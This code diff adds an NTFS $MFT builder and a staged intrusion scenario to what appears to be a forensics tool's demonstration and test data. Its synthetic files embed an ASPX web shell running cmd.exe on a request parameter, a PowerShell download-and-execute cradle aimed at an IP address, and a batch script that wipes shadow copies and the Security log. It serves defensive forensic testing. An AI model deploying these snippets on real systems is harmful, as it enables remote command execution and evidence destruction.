@@ -11,6 +11,7 @@ from __future__ import annotations
 
 import csv
 import random
+import struct
 from datetime import datetime, timedelta, timezone
 from pathlib import Path
 from typing import Callable
@@ -129,6 +130,153 @@ def build_demo_evidence(settings, log: Callable[..., None]) -> Path:
             placeholder.write_bytes(b"ElfFile\x00" + b"\x00" * 512)
     log(f"Simulated collection: {root} ({len(structure)} categories)", level="ok", step="collect")
     return root / "Logs"
+
+
+# --- demonstration $MFT ----------------------------------------------------
+def _filetime(moment: datetime) -> int:
+    delta = moment - datetime(1601, 1, 1, tzinfo=timezone.utc)
+    return (delta.days * 86400 + delta.seconds) * 10_000_000 + delta.microseconds * 10
+
+
+class MftBuilder:
+    """Writes real NTFS file records, for the demonstration and the tests: the
+    parser that reads them is the one that reads a real disk."""
+
+    def __init__(self) -> None:
+        self.records: dict[int, bytes] = {}
+        self.next = 40
+        self.folders: dict[str, tuple[int, int]] = {"": (5, 5)}
+        self._write(0, 1, "$MFT", (5, 5), born=datetime(2024, 3, 11, 8, 2, tzinfo=timezone.utc))
+        self._write(5, 5, ".", (5, 5), folder=True)
+
+    @staticmethod
+    def _attribute(kind: int, content: bytes, name: str = "", real_size: int | None = None) -> bytes:
+        label = name.encode("utf-16-le")
+        if real_size is not None:             # content kept elsewhere on the disk
+            start = 64 + len(label)
+            length = (start + 8 + 7) // 8 * 8
+            head = struct.pack("<IIBBHHHQQHHIQQQ", kind, length, 1, len(name), 64, 0, 0, 0,
+                               max(real_size // 4096, 0), start, 0, 0, (real_size + 4095) // 4096 * 4096,
+                               real_size, real_size)
+            return (head + label).ljust(length, b"\0")
+        start = (24 + len(label) + 7) // 8 * 8
+        length = (start + len(content) + 7) // 8 * 8
+        head = struct.pack("<IIBBHHHIHH", kind, length, 0, len(name), 24, 0, 0, len(content), start, 0)
+        return ((head + label).ljust(start, b"\0") + content).ljust(length, b"\0")
+
+    def _write(self, number: int, sequence: int, name: str, parent: tuple[int, int], *,
+               folder: bool = False, deleted: bool = False, born: datetime | None = None,
+               shown: datetime | None = None, modified: datetime | None = None, size: int | None = None,
+               content: bytes = b"", streams: dict[str, bytes | int] | None = None,
+               base: int = 0) -> None:
+        born = born or datetime(2024, 3, 11, 8, 5, 12, 345678, tzinfo=timezone.utc)
+        real = [_filetime(born)] * 4
+        visible = [_filetime(shown or born), _filetime(modified or shown or born), _filetime(born), _filetime(born)]
+        reference = parent[0] | parent[1] << 48
+        body = self._attribute(0x10, struct.pack("<4QIIII", *visible, 32, 0, 0, 0))
+        body += self._attribute(0x30, struct.pack("<Q4QQQII", reference, *real, 0, 0, 0, 0)
+                                + bytes([len(name), 1]) + name.encode("utf-16-le"))
+        if not folder:
+            body += self._attribute(0x80, content, real_size=size)
+        for stream, value in (streams or {}).items():
+            body += self._attribute(0x80, value if isinstance(value, bytes) else b"", stream,
+                                    None if isinstance(value, bytes) else value)
+        body += struct.pack("<II", 0xFFFFFFFF, 0)
+        flags = (0 if deleted else 1) | (2 if folder else 0)
+        record = bytearray(struct.pack("<4sHHQHHHHIIQHHI", b"FILE", 48, 3, 0, sequence, 1, 56, flags,
+                                       56 + len(body), 1024, base, 9, 0, number))
+        record = record.ljust(56, b"\0") + body
+        if len(record) > 1000:
+            raise ValueError(f"{name} does not fit in one record")
+        record = record.ljust(1024, b"\0")
+        # Same protection as NTFS: the end of each sector is swapped out.
+        record[48:50] = b"\x07\x00"
+        for index in (1, 2):
+            record[48 + 2 * index:50 + 2 * index] = record[index * 512 - 2:index * 512]
+            record[index * 512 - 2:index * 512] = b"\x07\x00"
+        self.records[number] = bytes(record)
+
+    def _folder(self, path: str) -> tuple[int, int]:
+        if path not in self.folders:
+            parent, _, name = path.rpartition("\\")
+            above = self._folder(parent)
+            self.folders[path] = (self.next, 1)
+            self._write(self.next, 1, name, above, folder=True)
+            self.next += 1
+        return self.folders[path]
+
+    def add(self, path: str, **details) -> int:
+        """`path` without the drive: Users\\bob\\file.txt"""
+        parent, _, name = path.rpartition("\\")
+        above, number = self._folder(parent), self.next
+        self.next += 1
+        self._write(number, 2 if details.get("deleted") else 1, name, above, **details)
+        if details.get("folder"):
+            self.folders[path] = (number, 1)
+        return number
+
+    def save(self, target: Path) -> Path:
+        target.parent.mkdir(parents=True, exist_ok=True)
+        with open(target, "wb") as handle:
+            for number in range(max(self.records) + 1):
+                handle.write(self.records.get(number, b"\0" * 1024))
+        return target
+
+
+def recycle_info(original: str, size: int, when: datetime) -> bytes:
+    """Content of a $I file of the Recycle Bin (Windows 10 layout)."""
+    text = original + "\0"
+    return struct.pack("<QQQI", 2, size, _filetime(when), len(text)) + text.encode("utf-16-le")
+
+
+def build_demo_mft(target: Path) -> Path:
+    """The file side of the scenario: same host, same hour, same tools."""
+    start = datetime.now(timezone.utc).replace(microsecond=417293) - timedelta(hours=6)
+    at = lambda minutes: start + timedelta(minutes=minutes)  # noqa: E731
+    before = lambda days: start - timedelta(days=days)       # noqa: E731
+    old = datetime(2021, 6, 5, 12, 10, 0, tzinfo=timezone.utc)
+    home = "Users\\j.martel"
+    disk = MftBuilder()
+    for name in ("kernel32.dll", "ntdll.dll", "cmd.exe", "lsass.exe", "notepad.exe", "svchost.exe"):
+        disk.add(f"Windows\\System32\\{name}", size=640_000)
+    for name in ("app.exe", "app.dll", "readme.txt"):
+        disk.add(f"Program Files\\Contoso\\{name}", size=2_400_000)
+    disk.add(home, folder=True, born=before(410))
+    zone = "[ZoneTransfer]\r\nZoneId=3\r\nHostUrl={}\r\n"
+    disk.add(f"{home}\\Downloads\\Invoice_4471.pdf.exe", size=412_672, born=at(-4),
+             streams={"Zone.Identifier": zone.format("https://cdn-update-delivery.xyz/Invoice_4471.zip").encode()})
+    disk.add(f"{home}\\Downloads\\budget-2026.xlsx", size=88_214, born=before(20), streams={
+        "Zone.Identifier": zone.format("https://intranet.corp.example/finance/budget-2026.xlsx").encode()})
+    disk.add(f"{home}\\AppData\\Local\\Temp\\svhost.exe", size=1_184_256, born=at(4), shown=old)
+    disk.add(f"{home}\\AppData\\Local\\Temp\\mimikatz.exe", size=1_355_264, born=at(13), deleted=True)
+    disk.add(f"{home}\\AppData\\Local\\Temp\\clean.bat", born=at(54), deleted=True, content=(
+        b"@echo off\r\nvssadmin delete shadows /all /quiet\r\nwevtutil cl Security\r\ndel /q %TEMP%\\*.exe\r\n"))
+    disk.add(f"{home}\\AppData\\Roaming\\svhost.exe", size=1_184_256, born=at(18), shown=old)
+    disk.add(f"{home}\\Documents\\notes.txt", born=before(3), content=b"Call the bank on Monday.\r\n",
+             streams={"update.ps1": b"IEX (New-Object Net.WebClient).DownloadString('hxxp://45.155.205.233/x')"})
+    disk.add("Windows\\Temp\\lsass.dmp", size=58_201_344, born=at(13), deleted=True)
+    disk.add("Windows\\Temp\\bkp.7z", size=4_402_653_184, born=at(58))
+    disk.add("Windows\\PSEXESVC.exe", size=383_872, born=at(42))
+    disk.add("inetpub\\wwwroot\\aspnet_client\\system.aspx", born=at(22), content=(
+        b'<%@ Page Language="C#" %><% System.Diagnostics.Process.Start("cmd.exe","/c "+Request["c"]); %>'))
+    disk.add("inetpub\\logs\\LogFiles\\W3SVC1\\u_ex261228.log", size=1_842_003, born=at(-300), deleted=True)
+    for name, code, first, last in (("WINWORD.EXE", "6AEB1DA9", before(90), at(-1)),
+                                    ("POWERSHELL.EXE", "59FC8F3D", before(60), at(3)),
+                                    ("SVHOST.EXE", "1F3C9A70", at(5), at(14)),
+                                    ("VSSADMIN.EXE", "7D22E5B1", at(50), at(50)),
+                                    ("7Z.EXE", "C4F1D0AA", at(57), at(58))):
+        disk.add(f"Windows\\Prefetch\\{name}-{code}.pf", size=24_000, born=first, modified=last)
+    for name, when in (("Invoice_4471", at(-3)), ("Payroll 2026", at(33)), ("Clients", at(34))):
+        disk.add(f"{home}\\AppData\\Roaming\\Microsoft\\Windows\\Recent\\{name}.lnk", size=1_204, born=when)
+    disk.add("$Recycle.Bin\\S-1-5-21-1004336348-1177238915-682003330-1104\\$IK3F9QX.docx", born=at(36),
+             content=recycle_info("C:\\Users\\j.martel\\Documents\\Payroll 2026.docx", 214_330, at(36)))
+    disk.add("Windows\\System32\\Tasks\\Microsoft\\Windows\\UpdateOrchestrator\\SysHealth", size=3_402, born=at(18))
+    disk.add("ProgramData\\AnyDesk", folder=True, born=at(27))
+    disk.add("Windows\\System32\\winevt\\Logs\\Microsoft-Windows-Sysmon%4Operational.evtx", size=69_632,
+             born=before(400), deleted=True)
+    disk.add(f"{home}\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt",
+             size=8_113, born=before(200), modified=at(40))
+    return disk.save(target)
 
 
 # --- demonstration system context -----------------------------------------
